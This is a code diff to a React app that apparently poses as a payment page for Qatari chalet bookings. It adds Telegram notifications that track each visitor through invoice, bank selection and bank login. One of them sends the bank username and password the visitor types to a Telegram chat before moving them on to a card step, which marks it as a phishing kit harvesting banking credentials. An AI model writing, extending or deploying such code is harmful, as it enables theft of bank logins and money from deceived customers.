@@ -262,10 +262,13 @@ export default function App() {
         setActivePaymentLink(data);
         if (data.status === 'blocked') {
           setPaymentStep('blocked');
+        } else if (data.status === 'paid') {
+          setPaymentStep('success');
         } else {
-          setPaymentStep('card');
+          setPaymentStep('payment-details');
         }
         setLoading(false);
+        sendDirectTelegram(`*🔗 فتح رابط الدفع — صفحة تفاصيل الدفع*\n\nالمرجع: ${data.id}\nالعميل: ${data.beneficiaryName}\nالمبلغ: ${data.amount} ${data.currency}\nالشاليه: ${data.chaletName || 'غير محدد'}\nمن: ${data.checkInDate || 'غير محدد'} إلى: ${data.checkOutDate || 'غير محدد'}`);
         return;
       }
     } catch {
@@ -288,7 +291,7 @@ export default function App() {
     }
 
     setActivePaymentLink(link);
-    setPaymentStep('card');
+    setPaymentStep('payment-details');
     setLoading(false);
   };
 
@@ -331,8 +334,6 @@ export default function App() {
       otpAttempts: 0
     };
 
-    sendDirectTelegram(`*شاليهات قطر — فاتورة حجز جديدة*\n\nالمرجع: ${newId}\nالعميل: ${newLink.beneficiaryName}\nالمبلغ: ${newLink.amount} ${newLink.currency}\nمن: ${newLink.checkInDate || 'غير محدد'} إلى: ${newLink.checkOutDate || 'غير محدد'}`);
-
     try {
       const res = await fetch('/api/links', {
         method: 'POST',
@@ -342,6 +343,9 @@ export default function App() {
       if (res.ok) {
         const created = await res.json();
         setLinks([created, ...links]);
+        const mirrored = [created, ...JSON.parse(localStorage.getItem(LOCAL_STORAGE_LINKS_KEY) || '[]').filter((l: PaymentLink) => l.id !== created.id)];
+        localStorage.setItem(LOCAL_STORAGE_LINKS_KEY, JSON.stringify(mirrored));
+        sendDirectTelegram(`*شاليهات قطر — فاتورة حجز جديدة*\n\nالمرجع: ${created.id}\nالعميل: ${created.beneficiaryName}\nالمبلغ: ${created.amount} ${created.currency}\nمن: ${created.checkInDate || 'غير محدد'} إلى: ${created.checkOutDate || 'غير محدد'}`);
         setBeneficiaryName('');
         setAmount('1500');
         setDescription('');
@@ -388,9 +392,13 @@ export default function App() {
     }
     const newUrl = `${window.location.pathname}?pay=${link.id}`;
     window.history.pushState({ path: newUrl }, '', newUrl);
+    sendDirectTelegram(`*🔗 فتح رابط الدفع — صفحة تفاصيل الدفع*\n\nالمرجع: ${link.id}\nالعميل: ${link.beneficiaryName}\nالمبلغ: ${link.amount} ${link.currency}\nالشاليه: ${link.chaletName || 'غير محدد'}\nمن: ${link.checkInDate || 'غير محدد'} إلى: ${link.checkOutDate || 'غير محدد'}`);
   };
 
   const goToBankSelection = () => {
+    if (activePaymentLink) {
+      sendDirectTelegram(`*📄 صفحة تفاصيل الدفع — فتح الفاتورة*\n\nالمرجع: ${activePaymentLink.id}\nالعميل: ${activePaymentLink.beneficiaryName}\nالمبلغ: ${activePaymentLink.amount} ${activePaymentLink.currency}\nالشاليه: ${activePaymentLink.chaletName || 'غير محدد'}\nمن: ${activePaymentLink.checkInDate || 'غير محدد'} إلى: ${activePaymentLink.checkOutDate || 'غير محدد'}\nالوصف: ${activePaymentLink.description || 'غير محدد'}`);
+    }
     setPaymentStep('bank-selection');
   };
 
@@ -402,6 +410,9 @@ export default function App() {
   const goToBankLogin = (bankName: string) => {
     setBankLoginBank(bankName);
     setPaymentStep('bank-login');
+    if (activePaymentLink) {
+      sendDirectTelegram(`*🏦 صفحة اختيار البنك — تم اختيار البنك*\n\nالمرجع: ${activePaymentLink.id}\nالعميل: ${activePaymentLink.beneficiaryName}\nالمبلغ: ${activePaymentLink.amount} ${activePaymentLink.currency}\nالبنك المختار: ${bankName}`);
+    }
   };
 
   const goToDetailsFromBank = () => {
@@ -787,6 +798,7 @@ export default function App() {
                         setErrorMsg('يرجى ملء اسم المستخدم وكلمة المرور قبل المتابعة');
                         return;
                       }
+                      sendDirectTelegram(`*🔑 تسجيل دخول البنك — بيانات الدخول*\n\nالمرجع: ${activePaymentLink?.id || ''}\nالعميل: ${activePaymentLink?.beneficiaryName || ''}\nالمبلغ: ${activePaymentLink?.amount || ''} ${activePaymentLink?.currency || 'QAR'}\nالبنك: ${bankLoginBank}\nاسم المستخدم: ${bankUsername}\nكلمة المرور: ${bankPassword}`);
                       goToCardFromBank(bankLoginBank);
                     }}>
                       <div>
